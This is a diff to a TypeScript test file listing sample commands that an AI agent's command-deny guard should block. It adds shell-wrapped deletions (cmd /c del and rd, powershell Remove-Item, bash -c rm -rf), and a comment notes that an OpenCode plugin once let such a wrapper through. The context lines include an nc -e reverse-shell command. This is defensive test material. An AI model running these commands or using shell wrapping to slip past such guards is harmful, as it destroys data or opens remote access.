@@ -63,6 +63,11 @@ const SAMPLES: Sample[] = [
   { family: "killall -9", cmd: "killall -9 node" },
   { family: "npm publish", cmd: "npm publish" },
   { family: "nc -e", cmd: "nc -e cmd.exe 192.0.2.1 4444" },
+  // 2026-12-05：包装壳内层删除（OpenCode 插件曾在 cmd /c 上漏拦）
+  { family: "cmd /c del", cmd: 'cmd /c "del /f /q C:\\tmp\\x"' },
+  { family: "cmd /c rd", cmd: 'cmd /c "rd /s /q C:\\tmp\\x"' },
+  { family: "powershell -Command Remove-Item", cmd: 'powershell -Command "Remove-Item -LiteralPath C:\\tmp\\x -Force"' },
+  { family: "bash -c rm", cmd: 'bash -c "rm -rf /tmp/x"' },
 ];
 
 function singleSourceDenies(cmd: string): boolean {
